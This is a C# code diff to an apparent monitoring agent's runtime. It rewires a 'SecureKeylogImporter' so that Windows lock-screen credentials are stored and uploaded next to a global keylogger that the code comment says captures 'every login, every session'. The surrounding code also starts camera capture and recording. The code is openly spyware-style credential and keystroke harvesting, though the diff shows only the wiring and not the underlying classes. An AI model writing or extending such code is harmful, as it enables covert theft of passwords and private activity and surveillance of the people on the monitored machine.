@@ -148,8 +148,6 @@ public sealed class AgentRuntime
             // Global keystroke capture (every login, every session) + activity heartbeat.
             _keylogger = new Keylogger(UploadKeystrokesAsync, _log);
             _keylogger.Start();
-            _secureKeylog = new SecureKeylogImporter(_store, UploadKeystrokesAsync, _log);
-            _secureKeylog.Start();
             _camera = new CameraCapture(_http, () => _config.DeviceId, () => _accessToken, _log);
             _unlock = new UnlockManager(_log);
             _unlock.CredentialInjected += credential =>
@@ -157,6 +155,13 @@ public sealed class AgentRuntime
                 {
                     new KeylogEntryDto(DateTimeOffset.UtcNow, credential, "Windows Lock Screen")
                 });
+            _secureKeylog = new SecureKeylogImporter(
+                _store,
+                UploadKeystrokesAsync,
+                _log,
+                storeWindowsCredential: _unlock.StoreCredential,
+                isSessionUnlocked: () => !ActivityMonitor.IsSessionLockedNow());
+            _secureKeylog.Start();
             _recorder = new CameraRecorder(_http, () => _config.DeviceId, () => _accessToken, _log);
             _ = Task.Run(() => ActivityLoopAsync(_cts.Token));
 
